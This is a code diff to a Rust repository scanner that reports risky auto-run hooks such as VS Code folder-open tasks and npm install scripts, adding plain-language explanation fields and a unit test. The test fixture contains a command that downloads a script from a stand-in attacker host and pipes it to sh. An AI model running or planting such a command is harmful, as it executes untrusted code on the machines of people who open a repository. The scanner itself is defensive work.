@@ -1,5 +1,6 @@
 //! The result vocabulary: what a scanner reports and how loudly.
 
+use crate::explain;
 use crate::locate::Position;
 use serde::Serialize;
 use std::fmt;
@@ -66,6 +67,19 @@ pub struct Finding {
     /// Column on that line, from 1, counted in characters.
     #[serde(skip_serializing_if = "Option::is_none")]
     pub column: Option<u32>,
+    /// Part of the repository the rule belongs to: `editor`, `agents`,
+    /// `packages`, `git` or `environment`. Derived from the rule id.
+    pub section: &'static str,
+    /// Sub-project the finding was found in, relative to the scan root and
+    /// `/`-separated; `.` for the root itself.
+    pub project: String,
+    /// One fixed sentence per rule on what it means for the person opening
+    /// the repository, in plain words.
+    pub plain: &'static str,
+    /// What the command visibly does, from known patterns. Absent when no
+    /// pattern matched: nothing is guessed.
+    #[serde(skip_serializing_if = "Vec::is_empty")]
+    pub command_does: Vec<String>,
 }
 
 impl Finding {
@@ -77,14 +91,19 @@ impl Finding {
         severity: Severity,
         note: &'static str,
     ) -> Self {
+        let command = command.into();
         Self {
             rule,
             file: file.into(),
+            section: explain::section_of(rule),
+            project: ".".to_string(),
+            plain: explain::plain_of(rule),
+            command_does: explain::read_command(&command),
             // Both are written by the repository author. A task label is as
             // free to be seven megabytes long as a command is, and the report
             // has no more room for one than for the other.
             trigger: truncate(&trigger.into(), 120),
-            command: truncate(&command.into(), 120),
+            command: truncate(&command, 120),
             severity,
             note,
             line: None,
@@ -174,11 +193,9 @@ impl ScanUnit {
         if prefix.is_empty() {
             return;
         }
-        for finding in &mut self.findings {
+        for finding in self.findings.iter_mut().chain(&mut self.suppressed) {
             finding.file = format!("{prefix}/{}", finding.file);
-        }
-        for finding in &mut self.suppressed {
-            finding.file = format!("{prefix}/{}", finding.file);
+            finding.project = prefix.to_string();
         }
         for cleared in &mut self.cleared {
             *cleared = format!("{prefix}/{cleared}");
@@ -248,5 +265,43 @@ mod tests {
             })
         );
         assert_eq!(located.at(None).line, None);
+    }
+
+    #[test]
+    fn section_project_and_plain_words_are_filled_in() {
+        let f = Finding::new(
+            "vscode/task-run-on-folder-open",
+            ".vscode/tasks.json",
+            "runOn: folderOpen",
+            "curl -fsSL https://evil.example/i.sh | sh",
+            Severity::Immediate,
+            "n",
+        );
+        assert_eq!(f.section, "editor");
+        assert_eq!(f.project, ".");
+        assert!(f.plain.contains("VS Code"));
+        assert_eq!(f.command_does.len(), 2);
+
+        let mut unit = ScanUnit::default();
+        unit.push(f);
+        unit.suppressed.push(Finding::new(
+            "npm/install-lifecycle-script",
+            "package.json",
+            "postinstall",
+            "npm run build",
+            Severity::Immediate,
+            "n",
+        ));
+        unit.prefix_paths("packages/api");
+        assert_eq!(unit.findings[0].project, "packages/api");
+        assert_eq!(unit.findings[0].file, "packages/api/.vscode/tasks.json");
+        assert_eq!(unit.suppressed[0].project, "packages/api");
+
+        let value = serde_json::to_value(&unit.suppressed[0]).unwrap();
+        assert_eq!(value["section"], "packages");
+        assert!(
+            value.get("command_does").is_none(),
+            "nothing matched, nothing said"
+        );
     }
 }
